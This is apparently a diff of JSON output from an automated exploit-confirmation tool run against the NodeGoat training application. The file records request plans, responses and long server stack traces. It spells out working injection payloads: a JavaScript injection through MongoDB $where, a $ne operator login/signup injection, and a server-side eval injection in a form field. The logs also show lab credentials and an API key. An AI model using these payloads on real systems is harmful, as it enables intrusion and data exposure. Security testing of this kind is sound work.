(/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at SessionHandler.isLoggedInMiddleware (/home/node/app/app/routes/session.js:38:20)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at Route.dispatch (/home/node/app/node_modules/express/lib/router/route.js:112:3)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at /home/node/app/node_modules/express/lib/router/index.js:281:22\n    at Function.process_params (/home/node/app/node_modules/express/lib/router/index.js:335:12)\n    at next (/home/node/app/node_modules/express/lib/router/index.js:275:10)\n    at serveStatic (/home/node/app/node_modules/serve-static/index.js:75:16)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nSyntaxError: missing } after function body :\n@:1:91\n\nMongoError: SyntaxError: missing } after function body :\n@:1:91\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nSyntaxError: missing } after function body :\n@:1:89\n\nMongoError: SyntaxError: missing } after function body :\n@:1:89\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
+            "logs": "  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nUpdated contributions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nSyntaxError: missing } after function body :\n@:1:104\n\nMongoError: SyntaxError: missing } after function body :\n@:1:104\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nError: pp1337 :\n@:1:59\n\nMongoError: Error: pp1337 :\n@:1:59\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
             "responses": [
               {
                 "method": "POST",
@@ -844,18 +842,26 @@
               },
               {
                 "method": "GET",
-                "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%2B%287%2A191%29%29%3B%20%2F%2F",
+                "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20var%20x%20%3D%20%27",
                 "status": 500,
                 "location": null,
-                "body": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: SyntaxError: missing } after function body :\n@:1:89\n\n</body>\n\n</html>"
+                "body": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: Error: pp1337 :\n@:1:59\n\n</body>\n\n</html>",
+                "marker_excerpt": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: Error: pp1337 :\n@:1:59\n\n</body>\n\n</html>"
               }
             ],
-            "baseline": [],
-            "marker_found_in_steps": [],
-            "judge": {
-              "confirmed": true,
-              "reason": "Injected JS reached MongoDB $where, producing MongoError SyntaxError from the injected payload, proving server-side query injection."
-            }
+            "baseline": [
+              {
+                "step": 2,
+                "path": "/allocations/x?threshold=x",
+                "status": 500,
+                "marker_in_baseline": false,
+                "error": null,
+                "excerpt": "Oops.. ERROR: No allocations found for the user"
+              }
+            ],
+            "marker_found_in_steps": [
+              2
+            ]
           }
         ],
         "plan": {
@@ -872,21 +878,21 @@
             },
             {
               "method": "GET",
-              "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%2B%287%2A191%29%29%3B%20%2F%2F",
+              "path": "/allocations/2?threshold=%27%3B%20throw%20new%20Error%28%27pp%27%20%2B%20%287%2A191%29%29%3B%20var%20x%20%3D%20%27",
               "headers": {},
               "body": null,
               "form": false
             }
           ],
           "marker": "pp1337",
-          "explanation": "Login as user1, then inject JS into threshold to throw a computed error; the error page reveals pp1337 only if $where executes."
+          "explanation": "Injected threshold breaks out of the string and throws an Error containing computed 7*191, which the error handler renders as pp1337."
         }
       },
       {
-        "finding_id": "POST /login:app/data/user-dao.js:91:0",
-        "vuln_type": "NoSQL injection",
-        "confirmed": false,
-        "proof": null,
+        "finding_id": "GET /allocations/:userId:app/data/allocations-dao.js:86:1",
+        "vuln_type": "NoSQL injection ($where)",
+        "confirmed": true,
+        "proof": "marker",
         "attempts": [
           {
             "n": 1,
@@ -895,10 +901,87 @@
           },
           {
             "n": 2,
-            "plan": null,
-            "problem": "reply had no steps list"
+            "plan": {
+              "steps": [
+                {
+                  "method": "POST",
+                  "path": "/login",
+                  "headers": {},
+                  "body": {
+                    "userName": "user1",
+                    "password": "User1_123"
+                  },
+                  "form": true
+                },
+                {
+                  "method": "GET",
+                  "path": "/allocations/2?threshold=%27%20%26%26%20(function()%7B%20throw%20%27pp%27%20%2B%20(7*191)%3B%20%7D)()%20%26%26%20%27",
+                  "headers": {},
+                  "body": null,
+                  "form": false
+                }
+              ],
+              "marker": "pp1337",
+              "explanation": "Injected JS into threshold breaks out of string and throws computed marker in $where; error page reflects it, proving arbitrary JS execution."
+            },
+            "problem": null,
+            "target_running": true,
+            "logs": "ions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nSyntaxError: missing } after function body :\n@:1:104\n\nMongoError: SyntaxError: missing } after function body :\n@:1:104\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nError: pp1337 :\n@:1:59\n\nMongoError: Error: pp1337 :\n@:1:59\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nuncaught exception: pp1337\nMongoError: uncaught exception: pp1337\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
+            "responses": [
+              {
+                "method": "POST",
+                "path": "/login",
+                "status": 302,
+                "location": "/dashboard",
+                "body": "Found. Redirecting to /dashboard"
+              },
+              {
+                "method": "GET",
+                "path": "/allocations/2?threshold=%27%20%26%26%20(function()%7B%20throw%20%27pp%27%20%2B%20(7*191)%3B%20%7D)()%20%26%26%20%27",
+                "status": 500,
+                "location": null,
+                "body": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: uncaught exception: pp1337\n</body>\n\n</html>",
+                "marker_excerpt": "<!doctype HTML>\n<html>\n\n<head>\n    <title>Internal Error</title>\n</head>\n\n<body>\n\n    Oops..\n    <br>MongoError: uncaught exception: pp1337\n</body>\n\n</html>"
+              }
+            ],
+            "baseline": [
+              {
+                "step": 2,
+                "path": "/allocations/x?threshold=x",
+                "status": 500,
+                "marker_in_baseline": false,
+                "error": null,
+                "excerpt": "Oops.. ERROR: No allocations found for the user"
+              }
+            ],
+            "marker_found_in_steps": [
+              2
+            ]
           }
-        ]
+        ],
+        "plan": {
+          "steps": [
+            {
+              "method": "POST",
+              "path": "/login",
+              "headers": {},
+              "body": {
+                "userName": "user1",
+                "password": "User1_123"
+              },
+              "form": true
+            },
+            {
+              "method": "GET",
+              "path": "/allocations/2?threshold=%27%20%26%26%20(function()%7B%20throw%20%27pp%27%20%2B%20(7*191)%3B%20%7D)()%20%26%26%20%27",
+              "headers": {},
+              "body": null,
+              "form": false
+            }
+          ],
+          "marker": "pp1337",
+          "explanation": "Injected JS into threshold breaks out of string and throws computed marker in $where; error page reflects it, proving arbitrary JS execution."
+        }
       },
       {
         "finding_id": "POST /signup:app/data/user-dao.js:104:0",
@@ -912,6 +995,18 @@
               "steps": [
                 {
                   "method": "POST",
+                  "path": "/login",
+                  "headers": {
+                    "content-type": "application/x-www-form-urlencoded"
+                  },
+                  "body": {
+                    "userName": "user1",
+                    "password": "User1_123"
+                  },
+                  "form": true
+                },
+                {
+                  "method": "POST",
                   "path": "/signup",
                   "headers": {
                     "content-type": "application/json"
@@ -920,22 +1015,29 @@
                     "userName": {
                       "$ne": null
                     },
-                    "email": "test@example.com",
                     "firstName": "Test",
                     "lastName": "User",
-                    "password": "Password1",
-                    "verify": "Password1"
+                    "password": "Test_123",
+                    "verify": "Test_123",
+                    "email": "test@example.com"
                   },
                   "form": false
                 }
               ],
               "marker": "User name already in use. Please choose another",
-              "explanation": "Sending userName as a MongoDB operator object bypasses string validation and makes findOne match any existing user, triggering the duplicate-username error that proves the NoSQL injection."
+              "explanation": "Sending userName as {$ne:null} makes findOne match an existing user, triggering the duplicate-username error only if the operator is interpreted."
             },
             "problem": null,
             "target_running": true,
-            "logs": "r.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nx is not defined\nReferenceError: x is not defined\n    at eval (eval at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24), <anonymous>:1:1)\n    at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at SessionHandler.isLoggedInMiddleware (/home/node/app/app/routes/session.js:38:20)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at Route.dispatch (/home/node/app/node_modules/express/lib/router/route.js:112:3)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at /home/node/app/node_modules/express/lib/router/index.js:281:22\n    at Function.process_params (/home/node/app/node_modules/express/lib/router/index.js:335:12)\n    at next (/home/node/app/node_modules/express/lib/router/index.js:275:10)\n    at serveStatic (/home/node/app/node_modules/serve-static/index.js:75:16)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nSyntaxError: missing } after function body :\n@:1:91\n\nMongoError: SyntaxError: missing } after function body :\n@:1:91\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nSyntaxError: missing } after function body :\n@:1:89\n\nMongoError: SyntaxError: missing } after function body :\n@:1:89\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
+            "logs": "ions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nSyntaxError: missing } after function body :\n@:1:104\n\nMongoError: SyntaxError: missing } after function body :\n@:1:104\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nError: pp1337 :\n@:1:59\n\nMongoError: Error: pp1337 :\n@:1:59\n\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\nuncaught exception: pp1337\nMongoError: uncaught exception: pp1337\n    at Function.MongoError.create (/home/node/app/node_modules/mongodb-core/lib/error.js:31:11)\n    at queryCallback (/home/node/app/node_modules/mongodb-core/lib/cursor.js:212:36)\n    at /home/node/app/node_modules/mongodb-core/lib/connection/pool.js:469:18\n    at processTicksAndRejections (internal/process/task_queues.js:79:11)\n",
             "responses": [
+              {
+                "method": "POST",
+                "path": "/login",
+                "status": 302,
+                "location": "/dashboard",
+                "body": "Found. Redirecting to /dashboard"
+              },
               {
                 "method": "POST",
                 "path": "/signup",
@@ -948,7 +1050,7 @@
             ],
             "baseline": [
               {
-                "step": 1,
+                "step": 2,
                 "path": "/signup",
                 "status": 200,
                 "marker_in_baseline": false,
@@ -957,12 +1059,24 @@
               }
             ],
             "marker_found_in_steps": [
-              1
+              2
             ]
           }
         ],
         "plan": {
           "steps": [
+            {
+              "method": "POST",
+              "path": "/login",
+              "headers": {
+                "content-type": "application/x-www-form-urlencoded"
+              },
+              "body": {
+                "userName": "user1",
+                "password": "User1_123"
+              },
+              "form": true
+            },
             {
               "method": "POST",
               "path": "/signup",
@@ -973,17 +1087,17 @@
                 "userName": {
                   "$ne": null
                 },
-                "email": "test@example.com",
                 "firstName": "Test",
                 "lastName": "User",
-                "password": "Password1",
-                "verify": "Password1"
+                "password": "Test_123",
+                "verify": "Test_123",
+                "email": "test@example.com"
               },
               "form": false
             }
           ],
           "marker": "User name already in use. Please choose another",
-          "explanation": "Sending userName as a MongoDB operator object bypasses string validation and makes findOne match any existing user, triggering the duplicate-username error that proves the NoSQL injection."
+          "explanation": "Sending userName as {$ne:null} makes findOne match an existing user, triggering the duplicate-username error only if the operator is interpreted."
         }
       }
     ],
@@ -1012,7 +1126,7 @@
                 "path": "/contributions",
                 "headers": {},
                 "body": {
-                  "preTax": "res.end('pp' + (7*191)); throw new Error('x')",
+                  "preTax": "res.end('pp'+(7*191))",
                   "afterTax": "0",
                   "roth": "0"
                 },
@@ -1020,11 +1134,11 @@
               }
             ],
             "marker": "pp1337",
-            "explanation": "Login as user1, then POST eval payload in preTax. If eval executes, server computes and returns pp1337 before throwing to stop further rendering."
+            "explanation": "Login as user1, then POST /contributions with preTax set to res.end('pp'+(7*191)). eval executes it, writing pp1337 to the response, proving server-side JS injection."
           },
           "problem": null,
           "target_running": true,
-          "logs": "unds\":16,\"bonds\":69}\ncountersCol.insert\n{\"result\":{\"ok\":1,\"n\":1},\"ops\":[{\"_id\":\"userId\",\"seq\":3}],\"insertedCount\":1,\"insertedIds\":[\"userId\"]}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":12,\"funds\":25,\"bonds\":63,\"_id\":\"6b24a94f8f3d6b0008a9209b\"},{\"userId\":2,\"stocks\":29,\"funds\":27,\"bonds\":44,\"_id\":\"6b24a94f8f3d6b0008a9209c\"},{\"userId\":3,\"stocks\":15,\"funds\":16,\"bonds\":69,\"_id\":\"6b24a94f8f3d6b0008a9209d\"}],\"insertedCount\":3,\"insertedIds\":[\"6b24a94f8f3d6b0008a9209b\",\"6b24a94f8f3d6b0008a9209c\",\"6b24a94f8f3d6b0008a9209d\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nx\nError: x\n    at eval (eval at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24), <anonymous>:1:32)\n    at ContributionsHandler.handleContributionsUpdate (/home/node/app/app/routes/contributions.js:32:24)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at SessionHandler.isLoggedInMiddleware (/home/node/app/app/routes/session.js:38:20)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at next (/home/node/app/node_modules/express/lib/router/route.js:137:13)\n    at Route.dispatch (/home/node/app/node_modules/express/lib/router/route.js:112:3)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at /home/node/app/node_modules/express/lib/router/index.js:281:22\n    at Function.process_params (/home/node/app/node_modules/express/lib/router/index.js:335:12)\n    at next (/home/node/app/node_modules/express/lib/router/index.js:275:10)\n    at serveStatic (/home/node/app/node_modules/serve-static/index.js:75:16)\n    at Layer.handle [as handle_request] (/home/node/app/node_modules/express/lib/router/layer.js:95:5)\n    at trim_prefix (/home/node/app/node_modules/express/lib/router/index.js:317:13)\n    at /home/node/app/node_modules/express/lib/router/index.js:284:7\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\n",
+          "logs": "sertedIds\":[1,2,3]}\nAllocations to insert:\n{\"userId\":1,\"stocks\":12,\"funds\":19,\"bonds\":69}\n{\"userId\":2,\"stocks\":40,\"funds\":30,\"bonds\":30}\n{\"userId\":3,\"stocks\":40,\"funds\":35,\"bonds\":25}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":12,\"funds\":19,\"bonds\":69,\"_id\":\"6b24b7181e54de0008a53286\"},{\"userId\":2,\"stocks\":40,\"funds\":30,\"bonds\":30,\"_id\":\"6b24b7181e54de0008a53287\"},{\"userId\":3,\"stocks\":40,\"funds\":35,\"bonds\":25,\"_id\":\"6b24b7181e54de0008a53288\"}],\"insertedCount\":3,\"insertedIds\":[\"6b24b7181e54de0008a53286\",\"6b24b7181e54de0008a53287\",\"6b24b7181e54de0008a53288\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 